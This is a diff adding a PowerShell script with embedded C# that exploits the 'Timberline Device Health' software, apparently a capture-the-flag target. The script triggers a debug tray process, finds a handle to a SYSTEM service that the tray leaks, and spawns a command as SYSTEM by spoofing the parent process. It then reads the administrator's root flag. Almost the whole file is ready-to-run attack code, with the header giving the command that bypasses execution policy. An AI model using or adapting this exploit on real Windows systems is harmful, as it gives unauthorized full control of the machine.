@@ -1,0 +1,75 @@
+# Timberline Device Health - leaked SYSTEM handle -> parent-process spoof -> SYSTEM
+# Run as the standard user:  powershell -ExecutionPolicy Bypass -File Root.ps1
+
+$log = "C:\ProgramData\Timberline Systems\Device Health\logs\TDHADEBUG.log"
+
+Add-Type @"
+using System;
+using System.Runtime.InteropServices;
+public class PS {
+  [StructLayout(LayoutKind.Sequential)] public struct SH {
+    public IntPtr Object; public IntPtr Pid; public IntPtr Handle; public uint Access;
+    public ushort Bt; public ushort Type; public uint Attr; public uint Res; }
+  [StructLayout(LayoutKind.Sequential,CharSet=CharSet.Unicode)] public struct SI {
+    public int cb; public string a,b,c; public int d,e,f,g,h,i,j,k; public short l,m; public IntPtr n,o,p,q; }
+  [StructLayout(LayoutKind.Sequential)] public struct SIEX { public SI si; public IntPtr lst; }
+  [StructLayout(LayoutKind.Sequential)] public struct PI { public IntPtr hp,ht; public int pid,tid; }
+  [DllImport("ntdll.dll")] static extern int NtQuerySystemInformation(int c,IntPtr i,int l,ref int r);
+  [DllImport("kernel32.dll",SetLastError=true)] static extern IntPtr OpenProcess(uint a,bool i,int p);
+  [DllImport("kernel32.dll",SetLastError=true)] static extern bool DuplicateHandle(IntPtr sp,IntPtr s,IntPtr tp,out IntPtr t,uint a,bool i,uint o);
+  [DllImport("kernel32.dll")] static extern IntPtr GetCurrentProcess();
+  [DllImport("kernel32.dll",SetLastError=true)] static extern int GetProcessId(IntPtr h);
+  [DllImport("kernel32.dll")] static extern bool CloseHandle(IntPtr h);
+  [DllImport("kernel32.dll",SetLastError=true)] static extern bool InitializeProcThreadAttributeList(IntPtr l,int c,int f,ref IntPtr s);
+  [DllImport("kernel32.dll",SetLastError=true)] static extern bool UpdateProcThreadAttribute(IntPtr l,uint f,IntPtr a,IntPtr v,IntPtr s,IntPtr p,IntPtr r);
+  [DllImport("kernel32.dll",SetLastError=true)] static extern bool CreateProcess(string ap,string cl,IntPtr pa,IntPtr ta,bool ih,uint fl,IntPtr env,string dir,ref SIEX si,out PI pi);
+  public static int Run(int trayPid,int svcPid,string cmd){
+    IntPtr hTray=OpenProcess(0x40,false,trayPid);
+    if(hTray==IntPtr.Zero){Console.WriteLine("[-] open tray fail "+Marshal.GetLastWin32Error());return 0;}
+    int len=0x10000,ret=0; IntPtr buf=Marshal.AllocHGlobal(len);
+    while(NtQuerySystemInformation(0x40,buf,len,ref ret)==unchecked((int)0xC0000004)){Marshal.FreeHGlobal(buf);len*=2;buf=Marshal.AllocHGlobal(len);}
+    long count=Marshal.ReadIntPtr(buf).ToInt64();
+    long baseAddr=buf.ToInt64()+IntPtr.Size*2; int sz=Marshal.SizeOf(typeof(SH)); IntPtr parent=IntPtr.Zero;
+    for(long k=0;k<count;k++){
+      SH h=(SH)Marshal.PtrToStructure((IntPtr)(baseAddr+k*sz),typeof(SH));
+      if(h.Pid.ToInt64()!=trayPid) continue;
+      IntPtr dup;
+      if(DuplicateHandle(hTray,h.Handle,GetCurrentProcess(),out dup,0,false,2)){
+        if(GetProcessId(dup)==svcPid){parent=dup;break;} CloseHandle(dup);}
+    }
+    if(parent==IntPtr.Zero){Console.WriteLine("[-] leaked svchost handle not found in tray");return 0;}
+    Console.WriteLine("[+] got SYSTEM handle, spawning child...");
+    SIEX si=new SIEX(); si.si.cb=Marshal.SizeOf(typeof(SIEX)); IntPtr lp=IntPtr.Zero;
+    InitializeProcThreadAttributeList(IntPtr.Zero,1,0,ref lp); si.lst=Marshal.AllocHGlobal(lp);
+    InitializeProcThreadAttributeList(si.lst,1,0,ref lp);
+    IntPtr pmem=Marshal.AllocHGlobal(IntPtr.Size); Marshal.WriteIntPtr(pmem,parent);
+    UpdateProcThreadAttribute(si.lst,0,(IntPtr)0x00020000,pmem,(IntPtr)IntPtr.Size,IntPtr.Zero,IntPtr.Zero);
+    PI pi; bool ok=CreateProcess(null,cmd,IntPtr.Zero,IntPtr.Zero,false,0x00080000,IntPtr.Zero,null,ref si,out pi);
+    Console.WriteLine(ok?("[+] spawned pid "+pi.pid+" as SYSTEM child"):("[-] CreateProcess fail "+Marshal.GetLastWin32Error()));
+    return ok?pi.pid:0;
+  }
+}
+"@
+
+New-Item -ItemType Directory -Force -Path C:\Temp | Out-Null
+
+for ($try=1; $try -le 6; $try++) {
+  Write-Host "[*] attempt $try : flipping debug switch"
+  New-Item -ItemType File -Force -Path $log | Out-Null
+  Start-Sleep -Seconds 5
+
+  $svc = (Get-CimInstance Win32_Service -Filter "Name='TimberlineDHS'").ProcessId
+  $tray = Get-CimInstance Win32_Process -Filter "Name='TimberlineHealthTray.exe'" |
+          Where-Object { $_.CommandLine -match '/debug' } | Select-Object -First 1
+  if (-not $svc -or -not $tray) { Write-Host "[-] svc/tray not ready yet"; continue }
+
+  Write-Host "[*] svchost(SYSTEM) PID=$svc  tray(/debug) PID=$($tray.ProcessId)"
+  $cmd = 'cmd.exe /c whoami > C:\Temp\who.txt 2>&1 & type C:\Users\Administrator\Desktop\root.txt > C:\Temp\root.txt 2>&1'
+  $pid2 = [PS]::Run([int]$tray.ProcessId, [int]$svc, $cmd)
+  if ($pid2 -ne 0) { Start-Sleep 2; break }
+}
+
+Write-Host "`n===== whoami ====="
+if (Test-Path C:\Temp\who.txt)  { Get-Content C:\Temp\who.txt }
+Write-Host "`n===== root flag ====="
+if (Test-Path C:\Temp\root.txt) { Get-Content C:\Temp\root.txt }
